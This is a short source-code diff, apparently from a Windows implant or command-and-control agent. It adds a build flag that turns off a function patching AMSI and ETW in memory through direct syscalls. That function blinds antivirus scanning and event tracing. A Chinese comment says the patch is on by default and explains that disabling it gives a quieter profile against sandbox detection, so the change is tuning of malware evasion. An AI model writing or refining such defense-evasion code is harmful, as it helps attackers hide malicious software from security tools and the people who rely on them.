@@ -35,8 +35,13 @@ static Connector* CreateConnector()
 #endif
 }
 
+/* AMSI/ETW 补丁：默认开启。沙盒会把它算成 系统敏感操作 + 保护属性变更；
+   需要更安静的行为面时，编译加 -DNO_AMSI_ETW_PATCH 关闭。 */
 static void PatchEtwAmsi()
 {
+#ifdef NO_AMSI_ETW_PATCH
+	return;
+#else
 	ULONG oldProt;
 
 	HMODULE hNtdll = GetModuleAddress(HASH_LIB_NTDLL);
@@ -89,6 +94,7 @@ static void PatchEtwAmsi()
 			NtProtectVirtualMemory_SYSCALL(NtCurrentProcess(), &pBase, &sz, oldProt, &oldProt);
 		}
 	}
+#endif
 }
 
 extern void mySleep(ULONG ms);
